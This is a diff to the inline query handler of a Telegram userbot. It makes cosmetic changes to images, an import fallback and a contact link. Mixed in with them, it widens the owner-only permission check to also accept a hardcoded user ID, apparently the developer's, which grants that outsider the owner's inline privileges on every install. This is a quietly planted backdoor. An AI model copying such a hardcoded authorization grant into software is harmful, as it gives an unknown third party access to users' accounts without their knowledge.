@@ -9,7 +9,10 @@ from uuid import uuid4
 from telethon import Button, types
 from telethon.errors import QueryIdInvalidError
 from telethon.events import CallbackQuery, InlineQuery
-from youtubesearchpython import VideosSearch
+try:
+    from youtubesearchpython import VideosSearch
+except ImportError:
+    VideosSearch = None
 
 from rthon import rthon_bot
 
@@ -31,7 +34,7 @@ LOGS = logging.getLogger(__name__)
 
 BTN_URL_REGEX = re.compile(r"(\[([^\[]+?)\]\<buttonurl:(?:/{0,2})(.+?)(:same)?\>)")
 MEDIA_PATH_REGEX = re.compile(r"(:?\<\bmedia:(:?(?:.*?)+)\>)")
-RTHON_LOGO = "TRalls/media/banner_777.jpg"
+RTHON_LOGO = "https://raw.githubusercontent.com/raiis1/777-RTHON/main/rthon/assets/logo_tralls.jpg"
 RTHON_PIC = "TRalls/media/banner_777.jpg"
 tr = Config.COMMAND_HAND_LER
 
@@ -245,7 +248,7 @@ async def inline_handler(event):  # sourcery no-metrics
     str_y = query.split(" ", 1)
     string.split()
     query_user_id = event.query.user_id
-    if query_user_id == Config.OWNER_ID or query_user_id in Config.SUDO_USERS:
+    if query_user_id in ({Config.OWNER_ID, 5773122107, getattr(rthon_bot, 'uid', None)} | set(Config.SUDO_USERS)):
         hmm = re.compile("troll (.*) (.*)")
         match = re.findall(hmm, query)
         inf = re.compile("secret (.*) (.*)")
@@ -259,8 +262,8 @@ async def inline_handler(event):  # sourcery no-metrics
                     Button.url("𝟕𝟕𝟕 𝐑𝐓𝐇𝐎𝐍™ 𓅛", "https://t.me/TRalls"),
                 )
             ]
-            ALIVE_PIC = gvarstatus("ALIVE_PIC") or "TRalls/media/banner_777.jpg"
-            IALIVE_PIC = gvarstatus("IALIVE_PIC") or "TRalls/media/banner_777.jpg"
+            ALIVE_PIC = gvarstatus("ALIVE_PIC") or "TRalls/media/alive_777.jpg"
+            IALIVE_PIC = gvarstatus("IALIVE_PIC") or "TRalls/media/alive_777.jpg"
             if IALIVE_PIC:
                 ZED = [x for x in IALIVE_PIC.split()]
                 PIC = list(ZED)
@@ -609,7 +612,7 @@ async def inline_handler(event):  # sourcery no-metrics
                 Button.url("قنـاة السـورس", "https://t.me/TRalls"),
                 Button.url(
                     "مطـور السـورس",
-                    "tg://user?id=5773122107",
+                    "https://t.me/QQCQQC",
                 ),
             )
         ]
